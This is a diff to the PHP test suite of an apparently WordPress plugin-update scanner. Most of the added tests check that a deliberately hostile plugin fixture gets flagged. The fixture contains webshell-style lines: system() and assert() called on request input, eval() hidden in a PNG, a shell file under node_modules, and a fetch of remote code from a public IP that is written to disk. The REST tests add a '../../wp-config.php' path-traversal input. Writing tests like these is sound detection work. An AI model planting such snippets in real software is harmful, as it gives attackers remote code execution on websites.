@@ -130,6 +130,63 @@ foreach ( array( 'surface-cron', 'surface-tables', 'surface-admin_pages', 'code-
 $added = (array) $sig['api']['added'];
 $t( 'api added kinds', array( 'sig_sync' ) === $added['cron'] && array( 'sig_log' ) === $added['tables'] && array( 'sig-admin' ) === $added['admin_pages'] && array( 'manage_options' ) === $added['capabilities'], $added );
 
+// A hostile update: every trick here used to pass without a finding.
+$put( "$root/b1/bad", array( 'bad.php' => "<?php\n/**\n * Plugin Name: Bad\n * Version: 1.0\n */\n", '.git/config' => "[core]\n" ) );
+$put(
+	"$root/b2/bad",
+	array(
+		'bad.php'                 => "<?php\n/**\n * Plugin Name: Bad\n * Version: 1.1\n */\n" .
+			"include __DIR__ . '/assets/logo.png';\n" .
+			"\$f = 'sys' . 'tem';\n\$f( \$_GET['c'] );\n" .
+			"call_user_func( 'assert', \$_POST['x'] );\n" .
+			"call_user_func( \$_POST['fn'], 1 );\n" .
+			"\$x = file_get_contents( 'http://185.220.101.7/p.txt' );\n" .
+			"\$_GET['a']( \$_GET['b'] );\n" .
+			"\$h = fopen( __DIR__ . '/x', 'w' ); fwrite( \$h, \$x );\n" .
+			"\$ok = \$callback( \$value ) && 'a' . 'b' && file_get_contents( __DIR__ . '/x.json' ) && include __DIR__ . '/views/row.php';\n",
+		'assets/logo.png'         => "\x89PNG\r\n\x1a\n\0\0" . '<?php ev' . 'al( $_POST["z"] );',
+		'node_modules/x/shell.php' => '<?php sys' . 'tem( $_GET["z"] );',
+		'.idea/w.php'             => "<?php echo 1;\n",
+		'docs/howto.md'           => "Use `<?php echo 1; ?>` in a template.\n",
+	)
+);
+$bad   = Report::build( array( 'old' => "$root/b1/bad", 'new' => "$root/b2/bad", 'folder' => 'bad' ) );
+$got   = $ids( $bad );
+$paths = wp_list_pluck( $bad['files'], 'path' );
+$t( 'folders named like clutter are compared in the new copy', in_array( 'node_modules/x/shell.php', $paths, true ) && in_array( '.idea/w.php', $paths, true ), $paths );
+$t( 'clutter only in the installed copy is left out', ! in_array( '.git/config', $paths, true ) && 0 === $bad['counts']['removed'], $paths );
+foreach ( array( 'code-embedded', 'code-include_odd', 'code-input_call', 'code-variable_call', 'code-obfuscated', 'code-dynamic', 'code-remote', 'code-writes', 'code-shell', 'hosts-ip' ) as $want ) {
+	$t( "finding $want", in_array( $want, $got, true ), $got );
+}
+$refs = array();
+foreach ( $bad['findings'] as $f ) {
+	$refs[ $f['id'] ] = $f['refs'];
+}
+$t( 'embedded PHP points at the image', 'assets/logo.png' === $refs['code-embedded'][0]['path'] && 1 === count( $refs['code-embedded'] ), $refs['code-embedded'] );
+$t( 'request-named calls are counted once each', array( 10, 12 ) === $refs['code-input_call'][0]['lines'], $refs['code-input_call'] );
+$t( 'a plain callback, a local file and a PHP include are fine', array( 8 ) === $refs['code-variable_call'][0]['lines'] && array( 6 ) === $refs['code-include_odd'][0]['lines'] && array( 7 ) === $refs['code-obfuscated'][0]['lines'], array( $refs['code-variable_call'], $refs['code-include_odd'], $refs['code-obfuscated'] ) );
+$t( 'private and loopback addresses are not reported', array() === CodeScan::hosts( 'http://127.0.0.1/x http://192.168.1.4/y http://10.0.0.2/z' ) && array( '8.8.4.4' => 1 ) === CodeScan::hosts( 'http://8.8.4.4/x' ) );
+
+// REST: who may do what.
+wp_set_current_user( 0 );
+do_action( 'rest_api_init' );
+$call = static function ( $route, $params ) {
+	$request = new WP_REST_Request( 'POST', '/patchmark/v1/' . $route );
+	$request->set_body_params( $params );
+	return rest_get_server()->dispatch( $request );
+};
+$t( 'REST refuses visitors', 401 === $call( 'review', array( 'source' => 'demo' ) )->get_status() && 401 === $call( 'integrity', array( 'plugin' => 'a/a.php' ) )->get_status() && 401 === $call( 'preferences', array( 'theme' => 'dark' ) )->get_status() );
+$sub = wp_insert_user( array( 'user_login' => 'pmk_check_' . wp_generate_password( 6, false ), 'user_pass' => wp_generate_password(), 'role' => 'subscriber' ) );
+wp_set_current_user( $sub );
+$t( 'REST refuses users who cannot update plugins', 403 === $call( 'review', array( 'source' => 'demo' ) )->get_status() && 403 === $call( 'integrity', array( 'plugin' => 'a/a.php' ) )->get_status() );
+$t( 'REST saves the theme for any user', 200 === $call( 'preferences', array( 'theme' => 'dark' ) )->get_status() && 'dark' === get_user_meta( $sub, 'patchmark_theme', true ) );
+require_once ABSPATH . 'wp-admin/includes/user.php';
+wp_delete_user( $sub );
+$admins = get_users( array( 'role' => 'administrator', 'number' => 1, 'fields' => 'ID' ) );
+wp_set_current_user( $admins ? (int) $admins[0] : 0 );
+$t( 'REST rejects path tricks and unknown plugins', 400 === $call( 'integrity', array( 'plugin' => '../../wp-config.php' ) )->get_status() && 404 === $call( 'integrity', array( 'plugin' => 'no-such/plugin.php' ) )->get_status() );
+wp_set_current_user( 0 );
+
 // Themes.
 $put( "$root/t1/check-theme", array( 'style.css' => "/*\nTheme Name: Check Theme\nVersion: 1.0\nAuthor: Kari\n*/\n", 'index.php' => "<?php\n" ) );
 $put( "$root/t2/check-theme", array( 'style.css' => "/*\nTheme Name: Check Theme\nVersion: 2.0\nAuthor: Kari\nTemplate: no-such-parent-theme\n*/\n", 'index.php' => "<?php\n" ) );
@@ -162,6 +219,10 @@ $t( 'checksums match', 'ok' === $ok['status'] && count( $sums ) === $ok['checked
 $sums['readme.txt']['md5'] = array( str_repeat( '0', 32 ) );
 $sums['gone.php']          = array( 'md5' => array( 'x' ), 'sha256' => array() );
 $put( "$root/installed/check-shop", array( 'new.php' => "<?php\n" ) );
+$sums['style.css'] = array( 'md5' => array( $sums['style.css']['md5'][0] ), 'sha256' => array( str_repeat( '0', 64 ) ) );
+$sha = Integrity::compare( $base, $sums, new Package( "$root/installed/check-shop" ) );
+$t( 'SHA-256 decides when WordPress.org has it', in_array( 'style.css', $sha['modified'], true ), $sha );
+$sums['style.css']['sha256'] = array( hash_file( 'sha256', "$root/installed/check-shop/style.css" ) );
 $bad = Integrity::compare( $base, $sums, new Package( "$root/installed/check-shop" ) );
 $t( 'checksums find modified, added and missing', 'changed' === $bad['status'] && array( 'readme.txt' ) === $bad['modified'] && array( 'new.php' ) === $bad['added'] && array( 'gone.php' ) === $bad['missing'], $bad );
 
@@ -174,6 +235,15 @@ $t( 'unified diff hunk', "@@ -1,3 +1,3 @@\n a\n-b\n+B\n c\n" === Markdown::unifi
 $demo = ClearanceClarence\Patchmark\Demo::report();
 $t( 'sample review builds and cleans up', is_array( $demo ) && ! empty( $demo['demo'] ) && count( $demo['files'] ) >= 20 && in_array( 'sample-shop/cart', (array) $demo['api']['added']->blocks ?? array(), true ) && ! preg_grep( '/patchmark-(?!check-)/', (array) glob( get_temp_dir() . 'patchmark-*' ) ), is_wp_error( $demo ) ? $demo->get_error_message() : $demo['counts'] );
 $t( 'sample review has serious findings', in_array( 'update-uri', $ids( $demo ), true ) || 2 <= count( array_keys( wp_list_pluck( $demo['findings'], 'severity' ), 'danger', true ) ), $ids( $demo ) );
+
+// Temporary folders.
+$stale = trailingslashit( get_temp_dir() ) . 'patchmark-' . wp_generate_password( 12, false, false );
+wp_mkdir_p( $stale );
+touch( $stale, time() - 2 * HOUR_IN_SECONDS );
+$fresh = ClearanceClarence\Patchmark\Remote::temp_dir();
+$t( 'stale temporary folders are swept, fresh ones kept', ! is_dir( $stale ) && is_dir( $fresh ) );
+ClearanceClarence\Patchmark\Remote::cleanup_all();
+$t( 'temporary folders are removed at the end of the request', ! is_dir( $fresh ) );
 
 // Clean up.
 require_once ABSPATH . 'wp-admin/includes/class-wp-filesystem-base.php';
